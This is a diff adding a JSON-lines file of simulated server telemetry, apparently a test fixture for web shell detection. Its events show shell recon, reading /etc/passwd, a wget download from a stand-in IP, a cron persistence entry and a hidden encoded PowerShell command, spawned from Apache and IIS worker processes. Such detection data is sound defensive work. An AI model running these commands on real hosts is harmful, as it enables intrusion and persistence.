@@ -1,0 +1,15 @@
+{"time": "2026-12-05T09:20:01+05:30", "host": "WEB-01", "event": "file_create", "path": "/var/www/html/wp-content/uploads/2026/12/team.jpg", "user": "www-data"}
+{"time": "2026-12-05T09:40:00+05:30", "host": "WEB-01", "event": "file_create", "path": "/var/www/html/wp-content/themes/site/footer.php", "user": "deploy_svc"}
+{"time": "2026-12-05T09:41:00+05:30", "host": "WEB-01", "event": "process", "parent": "/usr/sbin/apache2", "image": "/usr/bin/convert", "command_line": "convert team.jpg -resize 300x300 thumb.jpg", "user": "www-data"}
+{"time": "2026-12-05T09:45:00+05:30", "host": "IIS-01", "event": "process", "parent": "c:\\windows\\system32\\inetsrv\\w3wp.exe", "image": "c:\\windows\\system32\\inetsrv\\appcmd.exe", "command_line": "appcmd list site", "user": "iis_pool"}
+{"time": "2026-12-05T10:03:01+05:30", "host": "WEB-01", "event": "file_create", "path": "/var/www/html/wp-content/uploads/img_cache.php", "user": "www-data"}
+{"time": "2026-12-05T10:03:31+05:30", "host": "WEB-01", "event": "process", "parent": "/usr/sbin/apache2", "image": "/bin/sh", "command_line": "id", "user": "www-data"}
+{"time": "2026-12-05T10:03:56+05:30", "host": "WEB-01", "event": "process", "parent": "/usr/sbin/apache2", "image": "/bin/sh", "command_line": "uname -a", "user": "www-data"}
+{"time": "2026-12-05T10:04:21+05:30", "host": "WEB-01", "event": "process", "parent": "/usr/sbin/apache2", "image": "/bin/sh", "command_line": "cat /etc/passwd", "user": "www-data"}
+{"time": "2026-12-05T10:04:46+05:30", "host": "WEB-01", "event": "process", "parent": "/usr/sbin/apache2", "image": "/bin/sh", "command_line": "wget http://198.51.100.9/x.sh -O /tmp/.x", "user": "www-data"}
+{"time": "2026-12-05T10:05:11+05:30", "host": "WEB-01", "event": "process", "parent": "/usr/sbin/apache2", "image": "/bin/sh", "command_line": "sh -c 'echo \"* * * * * /tmp/.x\" | crontab -'", "user": "www-data"}
+{"time": "2026-12-05T11:10:02+05:30", "host": "IIS-01", "event": "file_create", "path": "c:\\inetpub\\wwwroot\\uploads\\help.aspx", "user": "iis_pool"}
+{"time": "2026-12-05T11:10:41+05:30", "host": "IIS-01", "event": "process", "parent": "c:\\windows\\system32\\inetsrv\\w3wp.exe", "image": "c:\\windows\\system32\\cmd.exe", "command_line": "cmd.exe /c whoami", "user": "iis_pool"}
+{"time": "2026-12-05T11:11:11+05:30", "host": "IIS-01", "event": "process", "parent": "c:\\windows\\system32\\inetsrv\\w3wp.exe", "image": "c:\\windows\\system32\\cmd.exe", "command_line": "cmd.exe /c net user", "user": "iis_pool"}
+{"time": "2026-12-05T11:11:41+05:30", "host": "IIS-01", "event": "process", "parent": "c:\\windows\\system32\\inetsrv\\w3wp.exe", "image": "c:\\windows\\system32\\cmd.exe", "command_line": "cmd.exe /c ipconfig /all", "user": "iis_pool"}
+{"time": "2026-12-05T11:12:11+05:30", "host": "IIS-01", "event": "process", "parent": "c:\\windows\\system32\\inetsrv\\w3wp.exe", "image": "c:\\windows\\system32\\powershell.exe", "command_line": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAG4AbwBwAGUAKQA=", "user": "iis_pool"}
